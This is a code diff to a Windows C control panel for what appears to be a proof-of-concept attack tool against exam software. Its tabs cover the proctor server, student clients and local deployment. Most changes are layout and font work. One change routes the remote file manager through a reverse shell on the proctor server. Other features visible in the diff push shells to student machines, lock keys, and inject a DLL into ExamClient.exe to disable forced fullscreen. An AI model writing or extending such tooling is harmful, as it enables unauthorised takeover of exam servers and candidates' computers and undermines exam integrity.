@@ -13,6 +13,8 @@ static HWND *g_page[3];
 static int g_pageN[3];
 static int g_curPage = 0;
 static HWND g2_list, g2_status, g2_push, g2_back, g2_log, g2_cmd, g2_send, g2_port;
+static HWND g2_portLbl;
+static HWND g2_btns[7];
 static HWND g3_srvpath, g3_clipath, g3_log;
 /* 文件管理目标：0=监考端 shell，1=考生 shell */
 static int g_fmStudent = 0;
@@ -21,8 +23,10 @@ static HWND f_win, f_path, f_list, f_status;
 static char f_cwd[MAX_PATH];
 
 static int fm_exec(const char *cmd, char **out, DWORD timeoutMs) {
+    /* 监考端文件管理走服务器上的反弹 shell（sh_exec），
+     * 考生端才走考生 shell（stu_exec）。之前这里写成了递归调用自己。 */
     return g_fmStudent ? stu_exec(cmd, out, timeoutMs)
-                       : fm_exec(cmd, out, timeoutMs);
+                       : sh_exec(cmd, out, timeoutMs);
 }
 
 /* ---------------- file manager ---------------- */
@@ -268,8 +272,21 @@ static void open_file_manager(void) {
     WNDCLASSA wc;
     RECT r;
     MSG msg;
+    char title[160];
     if (g_shell == INVALID_SOCKET) { logmsg("[!] 请先建立 shell"); return; }
+    if (g_fmStudent && g_student == INVALID_SOCKET) {
+        stu_log("[!] 请先连上考生 shell");
+        return;
+    }
     if (f_win) return;
+    if (g_fmStudent) {
+        if (g_stuCur >= 0 && g_stuCur < g_stuN)
+            snprintf(title, sizeof(title), "文件管理 - 考生端 (%s)", g_stu[g_stuCur].name);
+        else
+            snprintf(title, sizeof(title), "文件管理 - 考生端");
+    } else {
+        snprintf(title, sizeof(title), "文件管理 - 监考端");
+    }
     memset(&wc, 0, sizeof(wc));
     wc.lpfnWndProc = FileProc;
     wc.hInstance = GetModuleHandle(NULL);
@@ -279,7 +296,7 @@ static void open_file_manager(void) {
     RegisterClassA(&wc);
     r.left = 0; r.top = 0; r.right = 482; r.bottom = 360;
     AdjustWindowRect(&r, WS_OVERLAPPED | WS_CAPTION | WS_SYSMENU, FALSE);
-    f_win = CreateWindowExA(WS_EX_DLGMODALFRAME, "PocFileDlg", zh("远程文件管理"),
+    f_win = CreateWindowExA(WS_EX_DLGMODALFRAME, "PocFileDlg", zh(title),
                             WS_OVERLAPPED | WS_CAPTION | WS_SYSMENU,
                             CW_USEDEFAULT, CW_USEDEFAULT,
                             r.right - r.left, r.bottom - r.top,
@@ -362,6 +379,77 @@ static void show_page(int page) {
     if (page == 1) { show_stu_mode(g_stMode); update_page2(); }
     if (page == 2) InvalidateRect(g3_log, NULL, TRUE);
 }
+
+/* 统一字体：界面用雅黑，日志/命令用等宽字体，避免默认点阵字体发虚。 */
+static HFONT g_uiFont, g_monoFont;
+static BOOL CALLBACK font_cb(HWND h, LPARAM lp) {
+    SendMessageA(h, WM_SETFONT, (WPARAM)(HFONT)lp, TRUE);
+    return TRUE;
+}
+static void apply_fonts(void) {
+    g_uiFont = CreateFontA(-12, 0, 0, 0, FW_NORMAL, 0, 0, 0, DEFAULT_CHARSET,
+                           OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS,
+                           CLEARTYPE_QUALITY, DEFAULT_PITCH | FF_SWISS,
+                           "Microsoft YaHei UI");
+    if (!g_uiFont)
+        g_uiFont = CreateFontA(-12, 0, 0, 0, FW_NORMAL, 0, 0, 0, DEFAULT_CHARSET,
+                               OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS,
+                               CLEARTYPE_QUALITY, DEFAULT_PITCH | FF_SWISS,
+                               "Segoe UI");
+    g_monoFont = CreateFontA(-13, 0, 0, 0, FW_NORMAL, 0, 0, 0, DEFAULT_CHARSET,
+                             OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS,
+                             CLEARTYPE_QUALITY, FIXED_PITCH | FF_MODERN,
+                             "Consolas");
+    if (!g_monoFont) g_monoFont = g_uiFont;
+    if (g_uiFont) EnumChildWindows(g_main, font_cb, (LPARAM)g_uiFont);
+    if (g_monoFont) {
+        SendMessageA(g_log, WM_SETFONT, (WPARAM)g_monoFont, TRUE);
+        SendMessageA(g2_log, WM_SETFONT, (WPARAM)g_monoFont, TRUE);
+        SendMessageA(g3_log, WM_SETFONT, (WPARAM)g_monoFont, TRUE);
+        SendMessageA(g_cmd, WM_SETFONT, (WPARAM)g_monoFont, TRUE);
+        SendMessageA(g2_cmd, WM_SETFONT, (WPARAM)g_monoFont, TRUE);
+    }
+    if (g_tab) SendMessageA(g_tab, TCM_SETITEMSIZE, 0, MAKELPARAM(120, 26));
+}
+
+/* 窗口可缩放：日志、名单、命令框跟随窗口大小，其余控件保持左上对齐。 */
+static void layout(void) {
+    RECT rc;
+    int W, H;
+    if (!g_main || !g_tab) return;
+    GetClientRect(g_main, &rc);
+    W = rc.right;
+    H = rc.bottom;
+    if (W < 640) W = 640;
+    if (H < 500) H = 500;
+
+    MoveWindow(g_tab, 8, 8, W - 16, H - 16, TRUE);
+
+    if (g_log) MoveWindow(g_log, 12, 120, W - 24, H - 172, TRUE);
+    if (g_cmd) MoveWindow(g_cmd, 12, H - 44, W - 24 - 140, 28, TRUE);
+    if (g_send) MoveWindow(g_send, W - 24 - 132, H - 44, 132, 28, TRUE);
+
+    if (g2_status) MoveWindow(g2_status, 12, 44, W - 24 - 204, 20, TRUE);
+    if (g2_portLbl) MoveWindow(g2_portLbl, W - 196, 46, 56, 20, TRUE);
+    if (g2_port) MoveWindow(g2_port, W - 140, 44, 52, 24, TRUE);
+    if (g2_refresh) MoveWindow(g2_refresh, W - 84, 42, 72, 26, TRUE);
+
+    if (g2_list) MoveWindow(g2_list, 12, 76, W - 24, H - 76 - 200, TRUE);
+    if (g2_btns[0]) {
+        static const int xs[7] = {12, 148, 230, 312, 382, 452, 538};
+        static const int ws[7] = {130, 76, 76, 64, 64, 80, 70};
+        int i;
+        for (i = 0; i < 7; i++)
+            MoveWindow(g2_btns[i], xs[i], H - 194, ws[i], 28, TRUE);
+    }
+    if (g2_log) MoveWindow(g2_log, 12, H - 160, W - 24, 108, TRUE);
+    if (g2_cmd) MoveWindow(g2_cmd, 12, H - 44, W - 24 - 140, 28, TRUE);
+    if (g2_send) MoveWindow(g2_send, W - 24 - 132, H - 44, 132, 28, TRUE);
+
+    if (g3_log) MoveWindow(g3_log, 12, 272, W - 24, H - 292, TRUE);
+    if (g3_srvpath) MoveWindow(g3_srvpath, 148, 70, W - 172, 20, TRUE);
+    if (g3_clipath) MoveWindow(g3_clipath, 148, 166, W - 172, 20, TRUE);
+}
 void read_ports(void) {
     char hp[16], sp[16];
     GetWindowTextA(g_http, hp, sizeof(hp));
@@ -384,87 +472,109 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wp, LPARAM lp) {
 
         g_tab = CreateWindowExA(0, WC_TABCONTROL, "",
                                 WS_CHILD | WS_VISIBLE | TCS_TABS,
-                                8, 8, 624, 456, hwnd, (HMENU)ID_TAB, NULL, NULL);
+                                8, 8, 884, 616, hwnd, (HMENU)ID_TAB, NULL, NULL);
         memset(&tie, 0, sizeof(tie));
         tie.mask = TCIF_TEXT;
         tie.pszText = (char *)zh("监考端"); TabCtrl_InsertItem(g_tab, 0, &tie);
         tie.pszText = (char *)zh("考生端"); TabCtrl_InsertItem(g_tab, 1, &tie);
         tie.pszText = (char *)zh("本地部署"); TabCtrl_InsertItem(g_tab, 2, &tie);
 
-        /* ---- page 0: 监考端 (existing feature set) ---- */
-        mkp(0, "STATIC", zh("目标IP"), 0, 10, 52, 44, 20, 0);
-        g_ip = mkp(0, "EDIT", "127.0.0.1", WS_BORDER | ES_AUTOHSCROLL, 56, 50, 118, 22, ID_IP);
-        mkp(0, "STATIC", "HTTP", 0, 186, 52, 34, 20, 0);
-        g_http = mkp(0, "EDIT", "8091", WS_BORDER | ES_NUMBER, 222, 50, 52, 22, ID_HTTP);
-        mkp(0, "STATIC", zh("回连端口"), 0, 286, 52, 56, 20, 0);
-        g_port = mkp(0, "EDIT", "4444", WS_BORDER | ES_NUMBER, 344, 50, 52, 22, ID_PORT);
-        g_scan = mkp(0, "BUTTON", zh("扫描"), BS_PUSHBUTTON, 402, 50, 62, 22, ID_SCAN);
+        /* ---- page 0: 监考端 ---- */
+        mkp(0, "STATIC", zh("目标 IP"), 0, 12, 48, 50, 20, 0);
+        g_ip = mkp(0, "EDIT", "127.0.0.1", WS_BORDER | ES_AUTOHSCROLL, 64, 46, 120, 24, ID_IP);
+        mkp(0, "STATIC", "HTTP", 0, 196, 48, 34, 20, 0);
+        g_http = mkp(0, "EDIT", "8091", WS_BORDER | ES_NUMBER, 232, 46, 50, 24, ID_HTTP);
+        mkp(0, "STATIC", zh("回连端口"), 0, 294, 48, 56, 20, 0);
+        g_port = mkp(0, "EDIT", "4444", WS_BORDER | ES_NUMBER, 352, 46, 50, 24, ID_PORT);
+        g_scan = mkp(0, "BUTTON", zh("扫描"), BS_PUSHBUTTON, 410, 46, 60, 24, ID_SCAN);
 
-        mkp(0, "STATIC", zh("IP 模式"), 0, 10, 82, 80, 18, 0);
-        g_rdeploy = mkp(0, "BUTTON", zh("远程部署"), BS_PUSHBUTTON, 10, 102, 100, 26, ID_REMOTE_DEPLOY);
-        g_rrestore = mkp(0, "BUTTON", zh("远程还原"), BS_PUSHBUTTON, 118, 102, 100, 26, ID_REMOTE_RESTORE);
+        g_rdeploy = mkp(0, "BUTTON", zh("远程部署"), BS_PUSHBUTTON, 12, 82, 110, 28, ID_REMOTE_DEPLOY);
+        g_rrestore = mkp(0, "BUTTON", zh("远程还原"), BS_PUSHBUTTON, 128, 82, 110, 28, ID_REMOTE_RESTORE);
+        g_files = mkp(0, "BUTTON", zh("文件管理（下载 / 上传）"), BS_PUSHBUTTON,
+                      244, 82, 150, 28, ID_FILES);
 
-        g_files = mkp(0, "BUTTON", zh("文件管理（下载/上传）"), BS_PUSHBUTTON, 10, 170, 132, 26, ID_FILES);
-
-        g_log = mkp(0, "EDIT", "", WS_BORDER | ES_MULTILINE | ES_READONLY | WS_VSCROLL | ES_AUTOVSCROLL,
-                    8, 204, 600, 200, ID_LOG);
-        g_cmd = mkp(0, "EDIT", "", WS_BORDER | ES_AUTOHSCROLL, 8, 412, 500, 26, ID_CMD);
-        g_send = mkp(0, "BUTTON", zh("发送"), BS_PUSHBUTTON, 516, 412, 92, 26, ID_SEND);
+        g_log = mkp(0, "EDIT", "", WS_BORDER | ES_MULTILINE | ES_READONLY |
+                    WS_VSCROLL | ES_AUTOVSCROLL, 12, 120, 600, 328, ID_LOG);
+        g_cmd = mkp(0, "EDIT", "", WS_BORDER | ES_AUTOHSCROLL, 12, 456, 460, 28, ID_CMD);
+        g_send = mkp(0, "BUTTON", zh("发送"), BS_PUSHBUTTON, 492, 456, 120, 28, ID_SEND);
         EnableWindow(g_send, FALSE);
 
         /* ---- page 1: 考生端 ---- */
         g2_status = mkp(1, "STATIC", zh("不可用：请先在“监考端”页成功反弹 shell"),
-                        0, 10, 52, 350, 20, ID2_STATUS);
-        mkp(1, "STATIC", zh("学生端口"), 0, 368, 52, 56, 20, 0);
-        g2_port = mkp(1, "EDIT", "4445", WS_BORDER | ES_NUMBER, 428, 50, 54, 22, ID2_PORT);
-        g2_refresh = mkp(1, "BUTTON", zh("刷新名单"), BS_PUSHBUTTON, 494, 50, 94, 24, ID2_REFRESH);
+                        0, 12, 44, 396, 20, ID2_STATUS);
+        g2_portLbl = mkp(1, "STATIC", zh("学生端口"), 0, 428, 46, 56, 20, 0);
+        g2_port = mkp(1, "EDIT", "4445", WS_BORDER | ES_NUMBER, 484, 44, 52, 24, ID2_PORT);
+        g2_refresh = mkp(1, "BUTTON", zh("刷新名单"), BS_PUSHBUTTON, 540, 42, 72, 26, ID2_REFRESH);
+
         g2_list = mkp(1, "LISTBOX", "", WS_BORDER | WS_VSCROLL | LBS_NOTIFY,
-                      8, 82, 600, 196, ID2_LIST);
-        g2_push = mkp(1, "BUTTON", zh("对该考生下发 shell"), BS_PUSHBUTTON, 8, 286, 120, 26, ID2_PUSH);
-        g2_back = mkp(1, "BUTTON", zh("返回列表"), BS_PUSHBUTTON, 132, 286, 84, 26, ID2_BACK);
-        mkp(1, "BUTTON", zh("文件管理"), BS_PUSHBUTTON, 220, 286, 76, 26, ID2_FILES);
-        mkp(1, "BUTTON", zh("锁Win键"), BS_PUSHBUTTON, 300, 286, 58, 26, ID2_LOCK);
-        mkp(1, "BUTTON", zh("解Win键"), BS_PUSHBUTTON, 362, 286, 58, 26, ID2_UNLOCK);
-        mkp(1, "BUTTON", zh("关闭端"), BS_PUSHBUTTON, 424, 286, 72, 26, ID2_CLOSE);
-        mkp(1, "BUTTON", zh("重启"), BS_PUSHBUTTON, 500, 286, 56, 26, ID2_RESTART);
-        g2_log = mkp(1, "EDIT", "", WS_BORDER | ES_MULTILINE | ES_READONLY | WS_VSCROLL | ES_AUTOVSCROLL,
-                     8, 320, 600, 112, ID2_LOG);
-        g2_cmd = mkp(1, "EDIT", "", WS_BORDER | ES_AUTOHSCROLL, 8, 440, 500, 26, ID2_CMD);
-        g2_send = mkp(1, "BUTTON", zh("发送"), BS_PUSHBUTTON, 516, 440, 92, 26, ID2_SEND);
+                      12, 76, 600, 224, ID2_LIST);
+        g2_btns[0] = g2_push = mkp(1, "BUTTON", zh("对选中考生下发 shell"), BS_PUSHBUTTON,
+                                   12, 306, 130, 28, ID2_PUSH);
+        g2_btns[1] = g2_back = mkp(1, "BUTTON", zh("返回列表"), BS_PUSHBUTTON,
+                                   148, 306, 76, 28, ID2_BACK);
+        g2_btns[2] = mkp(1, "BUTTON", zh("文件管理"), BS_PUSHBUTTON,
+                         230, 306, 76, 28, ID2_FILES);
+        g2_btns[3] = mkp(1, "BUTTON", zh("锁 Win 键"), BS_PUSHBUTTON,
+                         312, 306, 64, 28, ID2_LOCK);
+        g2_btns[4] = mkp(1, "BUTTON", zh("解 Win 键"), BS_PUSHBUTTON,
+                         382, 306, 64, 28, ID2_UNLOCK);
+        g2_btns[5] = mkp(1, "BUTTON", zh("关闭考生端"), BS_PUSHBUTTON,
+                         452, 306, 80, 28, ID2_CLOSE);
+        g2_btns[6] = mkp(1, "BUTTON", zh("重启"), BS_PUSHBUTTON,
+                         538, 306, 70, 28, ID2_RESTART);
+
+        g2_log = mkp(1, "EDIT", "", WS_BORDER | ES_MULTILINE | ES_READONLY |
+                     WS_VSCROLL | ES_AUTOVSCROLL, 12, 342, 600, 106, ID2_LOG);
+        g2_cmd = mkp(1, "EDIT", "", WS_BORDER | ES_AUTOHSCROLL, 12, 456, 460, 28, ID2_CMD);
+        g2_send = mkp(1, "BUTTON", zh("发送"), BS_PUSHBUTTON, 492, 456, 120, 28, ID2_SEND);
         EnableWindow(g2_refresh, FALSE);
         EnableWindow(g2_push, FALSE);
         EnableWindow(g2_back, FALSE);
         EnableWindow(g2_send, FALSE);
 
         /* ---- page 2: 本地部署 ---- */
-        mkp(2, "STATIC", zh("监考端"), 0, 10, 52, 80, 18, 0);
-        mkp(2, "BUTTON", zh("选择监考端目录"), BS_PUSHBUTTON, 10, 74, 130, 26, ID3_SRV_DIR);
-        g3_srvpath = mkp(2, "STATIC", zh("（未选择）"), 0, 150, 80, 460, 18, 0);
-        mkp(2, "BUTTON", zh("启动监考端"), BS_PUSHBUTTON, 10, 106, 110, 26, ID3_SRV_START);
-        mkp(2, "BUTTON", zh("停止监考端"), BS_PUSHBUTTON, 128, 106, 110, 26, ID3_SRV_STOP);
+        mkp(2, "STATIC", zh("监考端"), 0, 12, 44, 120, 20, 0);
+        mkp(2, "BUTTON", zh("选择监考端目录"), BS_PUSHBUTTON, 12, 66, 130, 28, ID3_SRV_DIR);
+        g3_srvpath = mkp(2, "STATIC", zh("（未选择）"), 0, 148, 70, 464, 20, 0);
+        mkp(2, "BUTTON", zh("启动监考端"), BS_PUSHBUTTON, 12, 100, 110, 28, ID3_SRV_START);
+        mkp(2, "BUTTON", zh("停止监考端"), BS_PUSHBUTTON, 128, 100, 110, 28, ID3_SRV_STOP);
 
-        mkp(2, "STATIC", zh("考生端"), 0, 10, 146, 80, 18, 0);
-        mkp(2, "BUTTON", zh("选择考生端目录"), BS_PUSHBUTTON, 10, 168, 130, 26, ID3_CLI_DIR);
-        g3_clipath = mkp(2, "STATIC", zh("（未选择）"), 0, 150, 174, 460, 18, 0);
-        mkp(2, "STATIC", zh("实例数"), 0, 10, 204, 44, 18, 0);
-        g3_count = mkp(2, "EDIT", "1", WS_BORDER | ES_NUMBER, 60, 202, 44, 22, ID3_COUNT);
-        mkp(2, "STATIC", zh("起始座位"), 0, 116, 204, 60, 18, 0);
-        g3_seat = mkp(2, "EDIT", "1", WS_BORDER | ES_NUMBER, 182, 202, 44, 22, ID3_SEAT);
-        mkp(2, "BUTTON", zh("启动考生端"), BS_PUSHBUTTON, 240, 202, 96, 26, ID3_CLI_START);
-        mkp(2, "BUTTON", zh("停止考生端"), BS_PUSHBUTTON, 340, 202, 96, 26, ID3_CLI_STOP);
-        mkp(2, "BUTTON", zh("快速拉起虚拟考试"), BS_PUSHBUTTON, 440, 202, 150, 26, ID3_QUICK);
-        g3_nofs = mkp(2, "BUTTON", zh("取消强制全屏（外部窗口调整）"), BS_AUTOCHECKBOX,
-                      10, 236, 220, 22, ID3_NOFS);
-        mkp(2, "BUTTON", zh("导出所有日志(zip)"), BS_PUSHBUTTON,
-            240, 234, 160, 26, ID3_EXPORT);
-        g3_log = mkp(2, "EDIT", "", WS_BORDER | ES_MULTILINE | ES_READONLY | WS_VSCROLL | ES_AUTOVSCROLL,
-                     8, 262, 600, 170, ID3_LOG);
+        mkp(2, "STATIC", zh("考生端"), 0, 12, 140, 120, 20, 0);
+        mkp(2, "BUTTON", zh("选择考生端目录"), BS_PUSHBUTTON, 12, 162, 130, 28, ID3_CLI_DIR);
+        g3_clipath = mkp(2, "STATIC", zh("（未选择）"), 0, 148, 166, 464, 20, 0);
+        mkp(2, "STATIC", zh("实例数"), 0, 12, 200, 48, 20, 0);
+        g3_count = mkp(2, "EDIT", "1", WS_BORDER | ES_NUMBER, 64, 198, 50, 24, ID3_COUNT);
+        mkp(2, "STATIC", zh("起始座位"), 0, 126, 200, 60, 20, 0);
+        g3_seat = mkp(2, "EDIT", "1", WS_BORDER | ES_NUMBER, 190, 198, 50, 24, ID3_SEAT);
+        mkp(2, "BUTTON", zh("启动考生端"), BS_PUSHBUTTON, 252, 196, 100, 28, ID3_CLI_START);
+        mkp(2, "BUTTON", zh("停止考生端"), BS_PUSHBUTTON, 360, 196, 100, 28, ID3_CLI_STOP);
+        mkp(2, "BUTTON", zh("快速拉起虚拟考试"), BS_PUSHBUTTON, 468, 196, 144, 28, ID3_QUICK);
+        g3_nofs = mkp(2, "BUTTON", zh("取消强制全屏"), BS_AUTOCHECKBOX,
+                      12, 236, 140, 22, ID3_NOFS);
+        mkp(2, "BUTTON", zh("导出所有日志 (zip)"), BS_PUSHBUTTON,
+            164, 234, 160, 28, ID3_EXPORT);
+        g3_log = mkp(2, "EDIT", "", WS_BORDER | ES_MULTILINE | ES_READONLY |
+                     WS_VSCROLL | ES_AUTOVSCROLL, 12, 272, 600, 216, ID3_LOG);
 
+        apply_fonts();
+        layout();
         for (i = 0; i < 3; i++) {
             int k;
             for (k = 0; k < g_pageN[i]; k++) ShowWindow(g_page[i][k], i == 0 ? SW_SHOW : SW_HIDE);
         }
         g_curPage = 0;
+        return 0;
+    }
+
+    case WM_SIZE:
+        if (wp != SIZE_MINIMIZED) layout();
+        return 0;
+    case WM_GETMINMAXINFO:
+    {
+        RECT r = {0, 0, 640, 500};
+        AdjustWindowRect(&r, WS_OVERLAPPEDWINDOW, FALSE);
+        ((MINMAXINFO *)lp)->ptMinTrackSize.x = r.right - r.left;
+        ((MINMAXINFO *)lp)->ptMinTrackSize.y = r.bottom - r.top;
         return 0;
     }
 
@@ -756,11 +866,12 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wp, LPARAM lp) {
                     snprintf(m, sizeof(m), "[*] 已向 %d 个考生端进程注入取消全屏 DLL", n);
                     g3log(m);
                 } else if (find_process("ExamClient.exe")) {
-                    start_nofs_watch();
-                    g3log("[!] DLL 注入失败，已启用外部兜底");
+                    g3log("[!] DLL 注入失败，仅使用外部窗口兜底");
                 } else {
-                    g3log("[*] 已启用：下次启动考生端时注入取消全屏 DLL");
+                    g3log("[*] 未发现运行中的考生端，启动时会自动注入");
                 }
+                /* 注入成功也开外部兜底：DLL 可能因为时序错过窗体创建 */
+                start_nofs_watch();
             } else {
                 g_nofsOn = 0;
                 g3log("[*] 已关闭全屏取消（已注入的进程需重启考生端恢复）");
@@ -774,6 +885,8 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wp, LPARAM lp) {
         if (g_origRemote) free(g_origRemote);
         if (g_shell != INVALID_SOCKET) closesocket(g_shell);
         if (g_student != INVALID_SOCKET) closesocket(g_student);
+        if (g_uiFont) DeleteObject(g_uiFont);
+        if (g_monoFont && g_monoFont != g_uiFont) DeleteObject(g_monoFont);
         free(g_page[0]); free(g_page[1]); free(g_page[2]);
         DeleteCriticalSection(&g_capLock);
         WSACleanup();
